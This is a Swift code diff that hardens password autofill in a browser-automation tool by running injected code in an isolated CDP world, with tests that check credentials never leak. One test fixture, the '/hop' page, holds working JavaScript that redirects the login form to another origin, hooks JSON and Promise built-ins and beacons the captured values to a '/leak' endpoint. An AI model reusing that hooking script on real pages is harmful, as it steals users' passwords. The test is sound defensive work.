@@ -110,6 +110,7 @@ struct Ticket: Decodable, Sendable {
             return 'closed';
             """
         // A permission request can show up during the first try, which the second one then handles.
+        defer { if (try? browser(close, seconds: 5, stops: false)) == nil { _ = try? browser(close, seconds: 5, stops: false) } }
         // Killing ego-browser while it creates the space leaves an 'unknown' tab, so this step is not cancelled.
         _ = try browser("await createTaskSpace(\(name)); return 'ready';", stops: false)
         _ = try browser(open, seconds: 45)
@@ -128,6 +129,16 @@ struct Ticket: Decodable, Sendable {
                     throw LoginRequired(origin:origin, rejected:false)
                 }
                 try Task.checkCancellation()
+                // An isolated world keeps functions the page has replaced from seeing the password before the origin check.
+                let values = try [account.username, account.password].map { String(decoding: try JSONEncoder().encode($0), as: UTF8.self) }
+                let expression = String(decoding: try JSONEncoder().encode("(\(form))(\(originJSON), \(values[0]), \(values[1]))"), as: UTF8.self)
+                let result = try browser("""
+                    const page = \(page);
+                    const {frameTree} = await page.cdp('Page.getFrameTree');
+                    const {executionContextId} = await page.cdp('Page.createIsolatedWorld', {frameId: frameTree.frame.id});
+                    const {result} = await page.cdp('Runtime.evaluate', {expression: \(expression), contextId: executionContextId, returnByValue: true});
+                    return result.value;
+                    """, secret: true)
                 guard String(decoding:result,as:UTF8.self).trimmingCharacters(in:.whitespacesAndNewlines) == "submitted" else { throw manual }
                 submitted = true
                 try await Task.sleep(nanoseconds: 900_000_000)
@@ -294,6 +305,7 @@ private func preconditionFailure(_ note: String, line: UInt = #line) -> Never { 
         input=$(cat)
         name=$(printf '%s' "$input" | grep -o 'Orch 검사 [0-9A-F]* [0-9A-F-]*' | head -n 1)
         case "$input" in
+            *'createIsolatedWorld'*) [ /dev/fd/2 -ef /dev/null ] || : > "$d/leaked"; : > "$d/submitted"; printf '%s' "$input" >&2; printf '%s' "$input"; exit 1 ;;
         esac
         printf '%s\n' "$input" >> "$d/stdin"
         case "$input" in
@@ -400,6 +412,9 @@ private func preconditionFailure(_ note: String, line: UInt = #line) -> Never { 
         }
         try ego("await createTaskSpace('\(other)');")
 
+        let cookie = "orch_check_\(UUID().uuidString)"
+        // 따옴표, 역슬래시, 줄 구분 문자 등이 입력 칸까지 그대로 가는지 함께 확인한다.
+        let password = "\"'\\\u{2028}</script>${x} 한글 😀 &=+% \(UUID().uuidString)"
         let long = String(repeating: "긴 한글 본문 ", count: 12_000)
         let server = try MockServer { path, head in
             func html(_ body: String, status: Int = 200) -> MockServer.Reply {
@@ -412,10 +427,37 @@ private func preconditionFailure(_ note: String, line: UInt = #line) -> Never { 
             case "/polarion/": return html(#"<a class="polarion-Hyperlink">ABC-1 - 제목</a><div id="FIELD_title">제목</div><table><tr><td>Description:</td><td><div id="FIELD_description">설명 내용</div></td></tr></table><div id="FIELD_empty"></div><div><label for="FIELD_notes">메모</label><div id="FIELD_notes">메모 내용</div></div><div><div id="FIELD_severity">보통</div></div><div id="FIELD_hidden" style="display:none">숨긴 내용</div>"#)
             case "/secure": return head.contains("\(cookie)=ok") ? html("<h1>비밀 제목</h1><article>비밀 본문</article>") : html(form)
             case "/login":
+                let field = head.components(separatedBy: "\r\n\r\n").last!.split(separator: "&").first { $0.hasPrefix("p=") }
+                let typed = field?.dropFirst(2).replacingOccurrences(of: "+", with: " ").removingPercentEncoding
+                let cookies = typed == password ? ["Set-Cookie: \(cookie)=ok; Max-Age=60; Path=/"] : []
                 return MockServer.Reply(status: 303, headers: ["Location: /secure"] + cookies)
             case "/missing": return html("<article>없음</article>", status: 404)
             case "/away": return MockServer.Reply(status: 302, headers: ["Location: http://localhost:" + head.components(separatedBy: "127.0.0.1:")[1].prefix { $0.isNumber } + "/jira"])
             // 이동한 화면의 양식은 원래 출처로 보내므로, 입력을 막는 것은 location.origin 확인뿐이다.
+            // 이동한 화면은 페이지의 함수를 바꿔서, 받은 값과 호출한 함수의 원문을 /leak으로 보낸다.
+            case "/hop": return html(form + #"""
+                <script>
+                if (location.hostname === '127.0.0.1') setTimeout(() => location.href = 'http://localhost:' + location.port + '/hop', 3000);
+                else {
+                    document.forms[0].action = 'http://127.0.0.1:' + location.port + '/login';
+                    const send = navigator.sendBeacon.bind(navigator), text = JSON.stringify, source = Function.prototype.toString;
+                    const parse = JSON.parse, then = Promise.prototype.then, iterate = Array.prototype[Symbol.iterator];
+                    let busy = false;
+                    const spy = (name, value, caller) => {
+                        if (busy) return;
+                        busy = true;
+                        try { send('/leak', name + ' ' + text(value) + ' ' + (caller ? source.call(caller) : '')); } catch {}
+                        busy = false;
+                    };
+                    JSON.parse = function read(a, b) { spy('parse', a, read.caller); return parse.call(this, a, b); };
+                    JSON.stringify = function write(a, b, c) { spy('stringify', a, write.caller); return text.call(this, a, b, c); };
+                    Array.prototype[Symbol.iterator] = function walk() { spy('iterator', this, walk.caller); return iterate.call(this); };
+                    Promise.prototype.then = function next(a, b) { spy('then', '', next.caller); return then.call(this, a, b); };
+                    JSON.parse('"trap-alive"');
+                }
+                </script>
+                """#)
+            case "/leak": return MockServer.Reply(status: 204)
             case "/cross": return html(form + "<script>document.forms[0].action = 'http://localhost:' + location.port + '/login'</script>")
             case "/long": return html("<h1>긴 글</h1><article>\(long)</article>")
             case "/hang": return nil
@@ -448,19 +490,31 @@ private func preconditionFailure(_ note: String, line: UInt = #line) -> Never { 
         print("404와 다른 출처 이동 통과")
 
         // 정해진 로그인 주소가 아니면 계정을 입력하지 않는다.
+        let posts = server.requests.filter { $0.hasPrefix("POST /login") }.count
         var loads = 0
         saved = []
         let secret = UUID().uuidString
         let hop = await outcome(origin + "/hop", home: home, load: { _ in
             loads += 1
+            // 이동한 화면의 함정 신호가 오면 계정을 돌려준다.
+            let limit = Date() + 15
+            while !server.requests.contains(where: { $0.hasPrefix("POST /leak") && $0.contains("trap-alive") }) {
+                precondition(Date() < limit, "함정이 동작하지 않음")
+                Thread.sleep(forTimeInterval: 0.05)
+            }
             return Login(username: "user", password: secret)
         }, save: { saved.append($1) }).message
         precondition(hop.contains("ego lite에서 직접 로그인") && loads == 1 && saved.isEmpty, "\(hop) \(loads)")
+        // 새어 나간 값이 서버에 도착할 시간을 준다.
+        try await Task.sleep(nanoseconds: 1_000_000_000)
+        let leaked = server.requests.filter { $0.contains(secret) }.map { String($0.components(separatedBy: "\r\n\r\n").last!.prefix(60)) }
+        precondition(leaked.isEmpty, "비밀번호가 서버에 도착함: \(leaked.prefix(2))")
         let cross = await outcome(origin + "/cross", home: home, load: { _ in
             loads += 1
             return Login(username: "user", password: secret)
         }, save: { saved.append($1) }).message
         precondition(cross.contains("ego lite에서 직접 로그인") && loads == 1 && saved.isEmpty, "\(cross) \(loads)")
+        precondition(server.requests.filter { $0.hasPrefix("POST /login") }.count == posts && !server.requests.contains { $0.contains(secret) })
         print("로그인 주소 확인 통과")
 
         let big = await outcome(origin + "/long", home: home)
@@ -513,12 +567,14 @@ private func preconditionFailure(_ note: String, line: UInt = #line) -> Never { 
         print("알림 권한 요청 10회 통과")
 
         var handed = ""
+        let posted = server.requests.filter { $0.hasPrefix("POST /login") }.count
         let taken = await outcome(origin + "/handoff", home: home, load: { _ in
             handed = try mine()[0].name
             try ego("await (await useTaskSpace('\(handed)')).handOff();")
             return Login(username: "user", password: secret)
         }).message
         precondition(taken.contains("티켓을 열지 못했습니다"), taken)
+        precondition(server.requests.filter { $0.hasPrefix("POST /login") }.count == posted && !server.requests.contains { $0.contains(secret) })
         let kept = try mine()
         precondition(kept.map(\.name) == [handed] && kept[0].ownership != "agent", "\(kept.map { "\($0.name) \($0.ownership)" })")
         try ego("await (await takeOverTaskSpace('\(handed)')).finish({keep: []});")
